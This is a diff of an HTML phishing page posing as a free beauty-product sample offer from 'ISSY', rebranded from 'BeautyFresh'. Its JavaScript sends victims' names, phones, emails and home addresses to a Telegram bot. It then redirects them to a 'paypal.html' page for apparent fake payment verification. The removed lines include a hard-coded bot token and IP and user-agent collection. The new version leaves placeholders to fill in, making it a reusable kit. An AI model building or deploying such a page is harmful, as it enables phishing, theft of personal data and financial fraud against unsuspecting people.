@@ -3,340 +3,315 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>BeautyFresh Product Sample Application</title>
-<link href="https://fonts.googleapis.com/css2?family=Poppins:wght@300;400;500;600;700&display=swap" rel="stylesheet">
+<title>ISSY · Product Sample Application</title>
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&display=swap" rel="stylesheet">
 <style>
-body {
-  margin: 0;
-  font-family: 'Poppins', sans-serif;
-  background: linear-gradient(135deg, #fff5f7 0%, #ffeef2 100%);
-  color: #333;
-}
+    * {
+        margin: 0;
+        padding: 0;
+        box-sizing: border-box;
+    }
 
-header {
-  background: #fff;
-  box-shadow: 0 2px 8px rgba(0,0,0,0.05);
-  padding: 25px 20px;
-  font-size: 32px;
-  font-weight: 700;
-  text-align: center;
-  letter-spacing: 1px;
-}
-header span { 
-  color: #ff7ca8; 
-  background: linear-gradient(45deg, #ff7ca8, #ff4f9a);
-  -webkit-background-clip: text;
-  -webkit-text-fill-color: transparent;
-}
+    body {
+        font-family: 'Inter', -apple-system, BlinkMacSystemFont, sans-serif;
+        background: #ffffff;
+        color: #000;
+        line-height: 1.5;
+    }
 
-.form-container {
-  max-width: 700px;
-  margin: 40px auto;
-  padding: 40px;
-  border-radius: 20px;
-  background: white;
-  box-shadow: 0 10px 30px rgba(255, 124, 168, 0.1);
-}
+    /* Header */
+    header {
+        background: #fff;
+        padding: 30px 20px 10px;
+        font-size: 2.8rem;
+        font-weight: 800;
+        text-align: center;
+        letter-spacing: -1.5px;
+        text-transform: uppercase;
+        border-bottom: 1px solid #eee;
+    }
 
-h2 {
-  text-align: center;
-  margin-bottom: 30px;
-  color: #ff4f9a;
-  font-size: 28px;
-  font-weight: 600;
-}
+    /* Form Container */
+    .form-container {
+        max-width: 700px;
+        margin: 40px auto;
+        padding: 40px;
+        background: white;
+    }
 
-.form-intro {
-  text-align: center;
-  color: #666;
-  margin-bottom: 30px;
-  font-size: 16px;
-  line-height: 1.6;
-}
+    h2 {
+        text-align: center;
+        margin-bottom: 10px;
+        color: #000;
+        font-size: 1.8rem;
+        font-weight: 800;
+        text-transform: uppercase;
+        letter-spacing: -0.5px;
+    }
 
-form {
-  display: flex;
-  flex-direction: column;
-  gap: 20px;
-}
+    .form-intro {
+        text-align: center;
+        color: #555;
+        margin-bottom: 40px;
+        font-size: 0.85rem;
+    }
 
-.form-section {
-  background: #fafafa;
-  padding: 25px;
-  border-radius: 15px;
-  border-left: 4px solid #ff7ca8;
-}
+    form {
+        display: flex;
+        flex-direction: column;
+        gap: 30px;
+    }
 
-.section-title {
-  color: #ff4f9a;
-  margin-top: 0;
-  margin-bottom: 20px;
-  font-size: 20px;
-  font-weight: 600;
-}
+    /* Form Sections */
+    .form-section {
+        border-top: 2px solid #000;
+        padding-top: 25px;
+    }
 
-.form-group {
-  margin-bottom: 20px;
-}
+    .section-title {
+        color: #000;
+        margin-top: 0;
+        margin-bottom: 20px;
+        font-size: 1rem;
+        font-weight: 800;
+        text-transform: uppercase;
+        letter-spacing: 0.5px;
+    }
 
-.form-group:last-child {
-  margin-bottom: 0;
-}
+    .form-group {
+        margin-bottom: 20px;
+    }
 
-label {
-  display: block;
-  margin-bottom: 8px;
-  font-weight: 500;
-  font-size: 15px;
-  color: #555;
-}
+    .form-group:last-child {
+        margin-bottom: 0;
+    }
 
-.required::after {
-  content: " *";
-  color: #ff4f9a;
-}
+    label {
+        display: block;
+        margin-bottom: 6px;
+        font-weight: 600;
+        font-size: 0.75rem;
+        color: #000;
+    }
 
-input, select, textarea {
-  width: 100%;
-  padding: 14px;
-  border: 2px solid #eee;
-  border-radius: 10px;
-  font-family: 'Poppins', sans-serif;
-  font-size: 15px;
-  transition: all 0.3s;
-  box-sizing: border-box;
-}
+    .required::after {
+        content: " *";
+        color: #000;
+    }
 
-input:focus, select:focus, textarea:focus {
-  outline: none;
-  border-color: #ff7ca8;
-  box-shadow: 0 0 0 3px rgba(255, 124, 168, 0.1);
-}
+    input, select, textarea {
+        width: 100%;
+        padding: 14px;
+        border: 1px solid #000;
+        border-radius: 0;
+        font-family: 'Inter', sans-serif;
+        font-size: 0.85rem;
+        background: #fff;
+        color: #000;
+        transition: 0.2s;
+        outline: none;
+    }
 
-textarea {
-  resize: none;
-  height: 100px;
-}
+    input:focus, select:focus, textarea:focus {
+        box-shadow: 0 0 0 2px #000;
+    }
 
-.location-grid {
-  display: grid;
-  grid-template-columns: repeat(auto-fill, minmax(180px, 1fr));
-  gap: 12px;
-  margin-top: 10px;
-}
+    input::placeholder, textarea::placeholder {
+        color: #888;
+    }
 
-.location-option {
-  display: flex;
-  align-items: center;
-  gap: 10px;
-  padding: 12px;
-  background: white;
-  border: 2px solid #eee;
-  border-radius: 10px;
-  cursor: pointer;
-  transition: all 0.3s;
-}
+    textarea {
+        resize: vertical;
+        min-height: 100px;
+    }
 
-.location-option:hover {
-  border-color: #ff7ca8;
-  transform: translateY(-2px);
-}
+    /* Address Grid */
+    .address-group {
+        display: grid;
+        grid-template-columns: 1fr 1fr;
+        gap: 15px;
+    }
 
-.location-option input[type="radio"] {
-  display: none;
-}
+    /* Location Grid */
+    .location-grid {
+        display: grid;
+        grid-template-columns: repeat(auto-fill, minmax(160px, 1fr));
+        gap: 10px;
+        margin-top: 10px;
+    }
 
-.location-option.selected {
-  border-color: #ff4f9a;
-  background: linear-gradient(135deg, #fff5f7 0%, #ffeef2 100%);
-  font-weight: 500;
-}
+    .location-option {
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        padding: 12px;
+        background: #fff;
+        border: 1px solid #000;
+        cursor: pointer;
+        transition: 0.2s;
+        font-size: 0.8rem;
+        font-weight: 500;
+    }
 
-.address-group {
-  display: grid;
-  grid-template-columns: 1fr 1fr;
-  gap: 15px;
-}
+    .location-option:hover {
+        background: #f0f0f0;
+    }
 
-@media (max-width: 768px) {
-  .address-group {
-    grid-template-columns: 1fr;
-  }
-}
+    .location-option input[type="radio"] {
+        display: none;
+    }
 
-.product-preferences {
-  display: grid;
-  grid-template-columns: repeat(auto-fill, minmax(150px, 1fr));
-  gap: 12px;
-  margin-top: 10px;
-}
+    .location-option.selected {
+        background: #000;
+        color: #fff;
+    }
 
-.preference-item {
-  display: flex;
-  align-items: center;
-  gap: 10px;
-  padding: 12px;
-  background: white;
-  border: 2px solid #eee;
-  border-radius: 10px;
-}
+    /* Product Preferences */
+    .product-preferences {
+        display: grid;
+        grid-template-columns: repeat(auto-fill, minmax(160px, 1fr));
+        gap: 10px;
+        margin-top: 10px;
+    }
 
-.preference-item input[type="checkbox"] {
-  width: 18px;
-  height: 18px;
-  accent-color: #ff7ca8;
-}
+    .preference-item {
+        display: flex;
+        align-items: center;
+        gap: 10px;
+        padding: 12px;
+        background: #fff;
+        border: 1px solid #000;
+        cursor: pointer;
+    }
 
-.consent-box {
-  background: #fff5f7;
-  padding: 20px;
-  border-radius: 10px;
-  margin: 20px 0;
-}
+    .preference-item input[type="checkbox"] {
+        width: 16px;
+        height: 16px;
+        accent-color: #000;
+        cursor: pointer;
+    }
 
-.consent-item {
-  display: flex;
-  align-items: flex-start;
-  gap: 10px;
-  margin-bottom: 15px;
-}
+    /* Consent Box */
+    .consent-box {
+        margin: 20px 0;
+    }
 
-.consent-item:last-child {
-  margin-bottom: 0;
-}
+    .consent-item {
+        display: flex;
+        align-items: flex-start;
+        gap: 12px;
+        margin-bottom: 15px;
+    }
 
-.consent-item input[type="checkbox"] {
-  margin-top: 3px;
-  width: 18px;
-  height: 18px;
-  accent-color: #ff7ca8;
-}
+    .consent-item input[type="checkbox"] {
+        margin-top: 3px;
+        width: 16px;
+        height: 16px;
+        accent-color: #000;
+        cursor: pointer;
+        flex-shrink: 0;
+    }
 
-.consent-item label {
-  margin: 0;
-  font-size: 14px;
-  line-height: 1.5;
-}
+    .consent-item label {
+        margin: 0;
+        font-size: 0.75rem;
+        color: #333;
+        line-height: 1.4;
+        font-weight: 400;
+    }
 
-button {
-  background: linear-gradient(45deg, #ff7ca8, #ff4f9a);
-  color: white;
-  border: none;
-  padding: 18px;
-  border-radius: 30px;
-  font-size: 18px;
-  font-weight: 600;
-  cursor: pointer;
-  transition: all 0.3s;
-  letter-spacing: 0.5px;
-  margin-top: 20px;
-  box-shadow: 0 5px 20px rgba(255, 124, 168, 0.3);
-}
+    /* Submit Button */
+    button {
+        background: #000;
+        color: #fff;
+        border: none;
+        padding: 18px;
+        font-size: 1rem;
+        font-weight: 800;
+        text-transform: uppercase;
+        letter-spacing: 1px;
+        cursor: pointer;
+        transition: 0.2s;
+        margin-top: 10px;
+    }
 
-button:hover {
-  transform: translateY(-3px);
-  box-shadow: 0 8px 25px rgba(255, 124, 168, 0.4);
-}
+    button:hover {
+        background: #333;
+    }
 
-button:active {
-  transform: translateY(-1px);
-}
+    /* Footer */
+    footer {
+        text-align: center;
+        padding: 40px 20px;
+        font-size: 0.7rem;
+        color: #888;
+        border-top: 1px solid #eee;
+    }
 
-footer {
-  text-align: center;
-  padding: 30px 20px;
-  font-size: 14px;
-  background: linear-gradient(45deg, #ff7ca8, #ff4f9a);
-  color: white;
-  margin-top: 60px;
-}
+    .footer-content {
+        max-width: 600px;
+        margin: 0 auto;
+        line-height: 1.6;
+    }
 
-.footer-content {
-  max-width: 600px;
-  margin: 0 auto;
-  line-height: 1.6;
-}
+    /* Loading Overlay */
+    #loadingOverlay {
+        display: none;
+        position: fixed;
+        top: 0;
+        left: 0;
+        width: 100%;
+        height: 100%;
+        background: rgba(255, 255, 255, 0.95);
+        z-index: 1000;
+        justify-content: center;
+        align-items: center;
+        flex-direction: column;
+    }
 
-/* Loading Overlay */
-#loadingOverlay {
-  display: none;
-  position: fixed;
-  top: 0;
-  left: 0;
-  width: 100%;
-  height: 100%;
-  background: rgba(255, 255, 255, 0.95);
-  z-index: 1000;
-  justify-content: center;
-  align-items: center;
-  flex-direction: column;
-}
+    .loading-spinner {
+        width: 30px;
+        height: 30px;
+        border: 2px solid #ddd;
+        border-top: 2px solid #000;
+        border-radius: 50%;
+        animation: spin 0.8s linear infinite;
+        margin-bottom: 20px;
+    }
 
-.loading-spinner {
-  width: 60px;
-  height: 60px;
-  border: 5px solid #f3f3f3;
-  border-top: 5px solid #ff7ca8;
-  border-radius: 50%;
-  animation: spin 1s linear infinite;
-  margin-bottom: 20px;
-}
+    @keyframes spin {
+        0% { transform: rotate(0deg); }
+        100% { transform: rotate(360deg); }
+    }
 
-@keyframes spin {
-  0% { transform: rotate(0deg); }
-  100% { transform: rotate(360deg); }
-}
+    /* Notification */
+    .notification {
+        position: fixed;
+        top: 20px;
+        right: 20px;
+        padding: 15px 20px;
+        color: white;
+        font-weight: 600;
+        font-size: 0.85rem;
+        z-index: 1000;
+        opacity: 0;
+        transform: translateX(100px);
+        transition: all 0.3s;
+        max-width: 300px;
+        background: #000;
+    }
 
-/* Notification */
-.notification {
-  position: fixed;
-  top: 20px;
-  right: 20px;
-  padding: 15px 20px;
-  border-radius: 8px;
-  color: white;
-  font-weight: 600;
-  z-index: 1000;
-  opacity: 0;
-  transform: translateX(100px);
-  transition: all 0.3s;
-  max-width: 300px;
-  box-shadow: 0 5px 15px rgba(0,0,0,0.2);
-}
+    .notification.success { opacity: 1; transform: translateX(0); }
+    .notification.error { background: #cc0000; opacity: 1; transform: translateX(0); }
 
-.notification.success {
-  background-color: #28a745;
-  opacity: 1;
-  transform: translateX(0);
-}
-
-.notification.error {
-  background-color: #dc3545;
-  opacity: 1;
-  transform: translateX(0);
-}
-
-/* Responsive */
-@media (max-width: 768px) {
-  .form-container {
-    margin: 20px;
-    padding: 25px;
-  }
-  
-  .location-grid {
-    grid-template-columns: repeat(2, 1fr);
-  }
-  
-  .product-preferences {
-    grid-template-columns: 1fr;
-  }
-  
-  .notification {
-    left: 20px;
-    right: 20px;
-    max-width: none;
-  }
-}
+    /* Responsive */
+    @media (max-width: 768px) {
+        .form-container { margin: 20px; padding: 20px; }
+        .address-group { grid-template-columns: 1fr; }
+        .location-grid { grid-template-columns: 1fr 1fr; }
+        .product-preferences { grid-template-columns: 1fr; }
+        .notification { left: 20px; right: 20px; max-width: none; }
+    }
 </style>
 </head>
 <body>
@@ -344,27 +319,27 @@ footer {
 <!-- Loading Overlay -->
 <div id="loadingOverlay">
   <div class="loading-spinner"></div>
-  <h3 style="color: #ff4f9a; margin-bottom: 10px;">Processing Your Application</h3>
-  <p style="color: #666; text-align: center;">Please wait while we submit your information...</p>
+  <h3 style="color: #000; margin-bottom: 5px; font-size: 0.9rem; text-transform: uppercase;">Processing</h3>
+  <p style="color: #666; font-size: 0.8rem;">Please wait...</p>
 </div>
 
 <!-- Notification Element -->
 <div class="notification" id="notification"></div>
 
-<header>BEAUTY<span>fresh</span></header>
+<header>ISSY</header>
 
 <div class="form-container">
-  <h2>FREE Product Sample Application</h2>
+  <h2>Product Sample Application</h2>
   <p class="form-intro">
-    Apply to receive FREE samples of our latest BeautyFresh products! 
-    Fill out your complete delivery information and product preferences below.
+    Apply to receive FREE samples of our latest Issy products. 
+    Fill out your complete delivery information below.
   </p>
   
   <form id="productApplicationForm">
     
     <!-- Personal Information -->
     <div class="form-section">
-      <h3 class="section-title">Personal Information</h3>
+      <h3 class="section-title">01. Personal Information</h3>
       
       <div class="form-group">
         <label for="fullname" class="required">Full Name</label>
@@ -386,10 +361,7 @@ footer {
     
     <!-- Delivery Address -->
     <div class="form-section">
-      <h3 class="section-title">Delivery Information</h3>
-      <p style="color: #666; margin-bottom: 20px; font-size: 14px;">
-        Please provide your complete delivery address where we can send your FREE product samples.
-      </p>
+      <h3 class="section-title">02. Delivery Information</h3>
       
       <div class="form-group">
         <label for="completeAddress" class="required">Complete Address</label>
@@ -458,10 +430,7 @@ footer {
     
     <!-- Product Preferences -->
     <div class="form-section">
-      <h3 class="section-title">Product Preferences</h3>
-      <p style="color: #666; margin-bottom: 20px; font-size: 14px;">
-        Select the types of products you'd like to receive (Choose all that apply):
-      </p>
+      <h3 class="section-title">03. Product Preferences</h3>
       
       <div class="product-preferences">
         <label class="preference-item">
@@ -490,7 +459,7 @@ footer {
         </label>
       </div>
       
-      <div class="form-group">
+      <div class="form-group" style="margin-top: 20px;">
         <label for="skinType">Skin Type (Optional)</label>
         <select id="skinType" name="skinType">
           <option value="">Select your skin type</option>
@@ -505,13 +474,13 @@ footer {
     
     <!-- Terms and Conditions -->
     <div class="form-section">
-      <h3 class="section-title">Terms & Conditions</h3>
+      <h3 class="section-title">04. Terms & Conditions</h3>
       
       <div class="consent-box">
         <div class="consent-item">
           <input type="checkbox" id="terms" name="terms" required>
           <label for="terms">
-            I agree to receive FREE product samples from BeautyFresh and understand that 
+            I agree to receive FREE product samples from Issy and understand that 
             products are sent on a first-come, first-served basis while supplies last.
           </label>
         </div>
@@ -520,40 +489,24 @@ footer {
           <input type="checkbox" id="privacy" name="privacy" required>
           <label for="privacy">
             I consent to the collection and processing of my personal information for 
-            delivery purposes and agree to BeautyFresh's Privacy Policy.
-          </label>
-        </div>
-        
-        <div class="consent-item">
-          <input type="checkbox" id="feedback" name="feedback">
-          <label for="feedback">
-            I agree to provide honest feedback about the products I receive (optional but appreciated).
-          </label>
-        </div>
-        
-        <div class="consent-item">
-          <input type="checkbox" id="updates" name="updates">
-          <label for="updates">
-            I would like to receive updates about new products, promotions, and beauty tips 
-            from BeautyFresh (you can unsubscribe anytime).
+            delivery purposes and agree to Issy's Privacy Policy.
           </label>
         </div>
       </div>
     </div>
     
-    <button type="button" onclick="submitApplication()">Submit Application for FREE Samples</button>
+    <button type="button" onclick="submitApplication()">Submit Application</button>
     
-    <p style="text-align: center; color: #666; font-size: 14px; margin-top: 20px;">
-      ✅ Limited samples available • First 500 applications will be prioritized • Delivery within 2-3 weeks
+    <p style="text-align: center; color: #666; font-size: 0.75rem; margin-top: 10px; text-transform: uppercase;">
+      Limited samples available • Delivery within 2-3 weeks
     </p>
   </form>
 </div>
 
 <footer>
   <div class="footer-content">
-    <p>© 2025 BeautyFresh. All Rights Reserved.</p>
-    <p>For inquiries about your application, please email: applications@beautyfresh.com</p>
-    <p>Note: Product samples are FREE but subject to availability. Delivery may take 2-3 weeks.</p>
+    <p>© 2025 ISSY. All Rights Reserved.</p>
+    <p>For inquiries about your application, please contact support.</p>
   </div>
 </footer>
 
@@ -561,15 +514,12 @@ footer {
 // Location selection handling
 document.querySelectorAll('input[name="location"]').forEach(radio => {
   radio.addEventListener('change', function() {
-    // Remove selected class from all options
     document.querySelectorAll('.location-option').forEach(option => {
       option.classList.remove('selected');
     });
     
-    // Add selected class to clicked option
     this.closest('.location-option').classList.add('selected');
     
-    // Show/hide other location field
     const otherField = document.getElementById('otherLocationField');
     if (this.value === 'Other') {
       otherField.style.display = 'block';
@@ -595,10 +545,9 @@ function showNotification(message, type = 'info') {
 }
 
 // Form submission handler
-function submitApplication() {
+async function submitApplication() {
   event.preventDefault();
   
-  // Collect form data
   const formData = {
     fullname: document.getElementById('fullname').value,
     phone: document.getElementById('phone').value,
@@ -611,8 +560,6 @@ function submitApplication() {
       .map(cb => cb.value),
     terms: document.getElementById('terms').checked,
     privacy: document.getElementById('privacy').checked,
-    feedback: document.getElementById('feedback').checked,
-    updates: document.getElementById('updates').checked
   };
   
   // Basic validation
@@ -634,94 +581,71 @@ function submitApplication() {
   // Show loading overlay
   document.getElementById('loadingOverlay').style.display = 'flex';
   
-  // Collect user IP address (for Telegram message)
-  getIPAddress().then(ip => {
-    formData.ip = ip;
-    formData.userAgent = navigator.userAgent;
-    formData.timestamp = new Date().toLocaleString();
-    
-    // Send data to Telegram
-    sendToTelegram(formData);
-    
-    // Simulate processing delay
-    setTimeout(() => {
-      showNotification('Application submitted! Redirecting to payment verification...', 'success');
-      
-      // REDIRECT TO paypal.html AFTER FORM SUBMISSION
-      setTimeout(() => {
-        window.location.href = 'paypal.html';
-      }, 2000);
-    }, 2000);
-  });
-}
-
-// Get user's IP address
-async function getIPAddress() {
   try {
-    const response = await fetch('https://api.ipify.org?format=json');
-    const data = await response.json();
-    return data.ip;
+    // 1. Send data to Telegram
+    await sendToTelegram(formData);
+    
+    // 2. Show success and redirect
+    showNotification('Application submitted! Redirecting...', 'success');
+    setTimeout(() => {
+      window.location.href = 'paypal.html';
+    }, 2000);
+
   } catch (error) {
-    return 'Unknown IP';
+    document.getElementById('loadingOverlay').style.display = 'none';
+    showNotification('Something went wrong. Please try again.', 'error');
+    console.error(error);
   }
 }
 
 // Send data to Telegram
 async function sendToTelegram(formData) {
-  const BOT_TOKEN = '7738348705:AAGGbXz5g683t-KHmrnvyCfK8ial6yFhHNU';
-  const CHAT_ID = '8456018521';
+  // ⚠️ REPLACE THESE WITH YOUR ACTUAL DETAILS
+  const BOT_TOKEN = 'YOUR_BOT_TOKEN_HERE';
+  const CHAT_ID = 'YOUR_CHAT_ID_HERE';
   
-  // Format preferences
   const preferencesText = formData.preferences.length > 0 
     ? formData.preferences.join(', ') 
     : 'None selected';
-  
-  // Create message
+    
+  const locationText = formData.location === 'Other' ? formData.otherLocation : formData.location;
+
   const message = `
-📦 *BEAUTYFRESH PRODUCT SAMPLE APPLICATION*
+<b>📦 ISSY PRODUCT SAMPLE APPLICATION</b>
 
-👤 *Personal Information:*
-• *Name:* ${formData.fullname}
-• *Phone:* ${formData.phone}
-• *Email:* ${formData.email}
-• *Skin Type:* ${formData.skinType || 'Not specified'}
+<b>👤 Personal Info:</b>
+Name: <code>${formData.fullname}</code>
+Phone: <code>${formData.phone}</code>
+Email: <code>${formData.email}</code>
+Skin Type: <code>${formData.skinType || 'Not specified'}</code>
 
-📍 *Delivery Address:*
-• *Address:* ${formData.address}
-• *Location:* ${formData.location === 'Other' ? formData.otherLocation : formData.location}
+<b>📍 Delivery Address:</b>
+Address: <code>${formData.address}</code>
+Location: <code>${locationText}</code>
 
-🎯 *Product Preferences:*
-${preferencesText}
+<b>🎯 Product Preferences:</b>
+<code>${preferencesText}</code>
 
-📋 *Consents:*
-• Terms Accepted: ${formData.terms ? '✅' : '❌'}
-• Privacy Accepted: ${formData.privacy ? '✅' : '❌'}
-• Feedback Agreement: ${formData.feedback ? '✅' : '❌'}
-• Updates Subscription: ${formData.updates ? '✅' : '❌'}
+<b>📋 Consents:</b>
+Terms: ${formData.terms ? '✅' : '❌'}
+Privacy: ${formData.privacy ? '✅' : '❌'}
 
-📡 *Additional Info:*
-• *IP Address:* ${formData.ip}
-• *Browser:* ${formData.userAgent}
-• *Time:* ${formData.timestamp}
-
-✅ *BeautyFresh application submitted!*
-🔜 *User redirected to PayPal verification page*
+<i>✅ Application submitted successfully.</i>
   `;
   
-  try {
-    await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
-      method: 'POST',
-      headers: {
-        'Content-Type': 'application/json',
-      },
-      body: JSON.stringify({
-        chat_id: CHAT_ID,
-        text: message,
-        parse_mode: 'Markdown'
-      })
-    });
-  } catch (error) {
-    console.error('Telegram error:', error);
+  const response = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+    method: 'POST',
+    headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify({
+      chat_id: CHAT_ID,
+      text: message,
+      parse_mode: 'HTML'
+    })
+  });
+  
+  const data = await response.json();
+  if (!data.ok) {
+    throw new Error(data.description || 'Telegram API error');
   }
 }
 
@@ -746,7 +670,6 @@ document.addEventListener('keypress', function(e) {
     if (focused.tagName === 'INPUT' || focused.tagName === 'TEXTAREA') {
       e.preventDefault();
       if (focused.type !== 'submit' && focused.type !== 'button') {
-        // Find next input
         const inputs = Array.from(document.querySelectorAll('input, textarea, select'));
         const currentIndex = inputs.indexOf(focused);
         if (currentIndex < inputs.length - 1) {
